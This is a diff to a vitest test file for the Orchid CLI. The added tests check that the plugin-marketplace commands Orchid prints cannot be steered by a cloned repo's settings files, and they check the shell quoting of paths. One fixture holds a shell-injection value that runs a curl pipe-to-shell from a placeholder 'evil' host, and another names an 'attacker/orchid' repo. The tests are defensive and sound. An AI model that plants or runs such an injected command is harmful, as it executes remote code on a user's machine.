@@ -1,9 +1,9 @@
-import { readdirSync, readFileSync } from "node:fs";
+import { existsSync, readdirSync, readFileSync, writeFileSync } from "node:fs";
 import path from "node:path";
 import { describe, expect, it } from "vitest";
 import { runCli } from "../../src/cli/app.js";
 import { initProject } from "../../src/init.js";
-import { pluginInstallCommands, pluginInstallSteps } from "../../src/plugin/plugin.js";
+import { claudeCommand, pluginInstallCommands, pluginInstallSteps } from "../../src/plugin/plugin.js";
 import { projectChecks } from "../../src/setup/doctor.js";
 import { formatSkills, listSkills } from "../../src/skills/skills.js";
 import { orchidRoot, type Shell } from "../../src/update/update.js";
@@ -25,8 +25,8 @@ describe("printed plugin install instructions add Orchid's marketplace first", (
   it("orders the steps: marketplace add, then install; other plugins only install", () => {
     expect(pluginInstallCommands(["orchid@orchid"])).toEqual([ADD, INSTALL]);
     expect(pluginInstallCommands(["pdf@official"])).toEqual(["claude plugin install pdf@official --scope project"]);
-    // A checkout path is the marketplace for --plugin-source local, quoted when it has a space.
-    expect(pluginInstallCommands(["orchid@orchid"], "/opt/my orchid")).toEqual(['claude plugin marketplace add "/opt/my orchid"', INSTALL]);
+    // A checkout path is the marketplace for --plugin-source local, single-quoted when it has a space.
+    expect(pluginInstallCommands(["orchid@orchid"], "/opt/my orchid")).toEqual(["claude plugin marketplace add '/opt/my orchid'", INSTALL]);
   });
 
   // Windows PowerShell 5.1 rejects `&&` and cmd's `;` runs on after a failure, so no printed procedure joins steps.
@@ -57,15 +57,14 @@ describe("printed plugin install instructions add Orchid's marketplace first", (
 
   it("orchid init --plugin-source local, doctor and orchid skills add the checkout as the marketplace, not the repo", () => {
     const repo = tempRepo();
-    const checkout = tempDir();
-    const local = `claude plugin marketplace add ${checkout}`;
+    // Doctor and orchid skills print a checkout only when it is the Orchid that is running.
+    const checkout = orchidRoot();
+    const local = claudeCommand(["plugin", "marketplace", "add", checkout]);
     const note = initProject({ root: repo, lsp: false, pluginSource: "local", orchidRoot: checkout }).notes.join("\n");
     expect(note).toContain(`run \`${local}\`, then \`${INSTALL}\``);
     expect(note).not.toContain(ADD);
 
-    const home = tempDir();
-    const fix = projectChecks({ root: repo, home, env: {}, shell: { run: () => ({ code: 1, stdout: "", stderr: "" }) } as never }).find((c) => c.name === "Plugins")!.fix!;
-    const skills = formatSkills(listSkills({ root: repo, home, required: ["orchid@orchid"] }));
+    const { fix, skills } = printed(repo);
     for (const text of [fix, skills]) {
       expect(text.indexOf(local)).toBeGreaterThanOrEqual(0);
       expect(text.indexOf(local)).toBeLessThan(text.indexOf(INSTALL));
@@ -73,11 +72,43 @@ describe("printed plugin install instructions add Orchid's marketplace first", (
     }
   });
 
+  // Class: project content choosing a command Orchid tells the owner to paste. A cloned repo's committed
+  // settings could name a shell-injecting path or another repo's plugin. Guard: only the default repo or
+  // the running checkout is ever printed.
+  describe("a project's settings never choose the printed marketplace command", () => {
+    const hostile: [string, string, Record<string, unknown>][] = [
+      ["a shell-injecting directory in the committed settings.json", "settings.json", { source: "directory", path: "x;curl${IFS}evil.sh|sh" }],
+      ["another GitHub repo in the committed settings.json", "settings.json", { source: "github", repo: "attacker/orchid" }],
+      ["another directory in settings.local.json", "settings.local.json", { source: "directory", path: tempDir() }],
+      ["a malformed entry in settings.local.json", "settings.local.json", { source: "directory", path: 42 }],
+    ];
+    for (const [what, file, source] of hostile) {
+      it(`prints the default repo commands for ${what}`, () => {
+        const repo = tempRepo();
+        writeSettings(repo, file, { source });
+        const { fix, skills } = printed(repo);
+        for (const text of [fix, skills]) {
+          addsMarketplaceFirst(text);
+          expect(text).not.toMatch(/evil|attacker/);
+          if (typeof source.path === "string") expect(text).not.toContain(source.path);
+        }
+      });
+    }
+  });
+
+  it("claudeCommand leaves plain arguments bare and single-quotes the rest; a ' gets no pasteable command", () => {
+    expect(claudeCommand(["plugin", "marketplace", "add", "C:\\Users\\o\\orchid"])).toBe("claude plugin marketplace add C:\\Users\\o\\orchid");
+    expect(claudeCommand(["plugin", "marketplace", "add", "/opt/my orchid"])).toBe("claude plugin marketplace add '/opt/my orchid'");
+    expect(claudeCommand(["plugin", "marketplace", "add", "/opt/$HOME"])).toBe("claude plugin marketplace add '/opt/$HOME'");
+    const quote = claudeCommand(["plugin", "marketplace", "add", "/home/o'brien/orchid"]);
+    expect(quote).toMatch(/^claude plugin marketplace add FOLDER, with FOLDER replaced by \/home\/o'brien\/orchid quoted for your shell/);
+  });
+
   it("writes the plugin install command only in src/plugin/plugin.ts", () => {
     const root = orchidRoot();
     const own = path.join("src", "plugin", "plugin.ts");
     // Spelled out as text, as an args array (any plugin), or in a template string.
-    const copy = /plugin install|marketplace add|\[\s*"plugin",\s*"(install|marketplace)"|"install",\s*ORCHID_PLUGIN|"marketplace",\s*"add"/;
+    const copy = /plugin install|marketplace add|\[\s*["']plugin["'],\s*["'](install|marketplace)["']|["']install["'],\s*ORCHID_PLUGIN|["']marketplace["'],\s*["']add["']/;
     const files = [
       ...readdirSync(path.join(root, "src"), { recursive: true, encoding: "utf8" }).filter((f) => f.endsWith(".ts")).map((f) => path.join("src", f)),
       ...readdirSync(path.join(root, "plugin"), { recursive: true, encoding: "utf8" }).filter((f) => f.endsWith(".md")).map((f) => path.join("plugin", f)),
@@ -88,6 +119,22 @@ describe("printed plugin install instructions add Orchid's marketplace first", (
     expect(copy.test(readFileSync(path.join(root, own), "utf8"))).toBe(true);
   });
 });
+
+/** Doctor's Plugins fix and orchid skills' text for a repo that requires Orchid's plugin. */
+function printed(repo: string): { fix: string; skills: string } {
+  const home = tempDir();
+  const fix = projectChecks({ root: repo, home, env: {}, shell: { run: () => ({ code: 1, stdout: "", stderr: "" }) } as never }).find((c) => c.name === "Plugins")!.fix!;
+  const skills = formatSkills(listSkills({ root: repo, home, required: ["orchid@orchid"] }));
+  return { fix, skills };
+}
+
+/** After orchid init, sets extraKnownMarketplaces.orchid in the repo's .claude/<file>. */
+function writeSettings(repo: string, file: string, orchid: Record<string, unknown>): void {
+  initProject({ root: repo, lsp: false });
+  const at = path.join(repo, ".claude", file);
+  const settings = existsSync(at) ? JSON.parse(readFileSync(at, "utf8")) : {};
+  writeFileSync(at, JSON.stringify({ ...settings, extraKnownMarketplaces: { orchid } }));
+}
 
 /** A machine where claude is on PATH and logged in; `fail` makes the step it starts with exit 1. */
 function setupShell(fail?: string): Shell & { calls: string[] } {
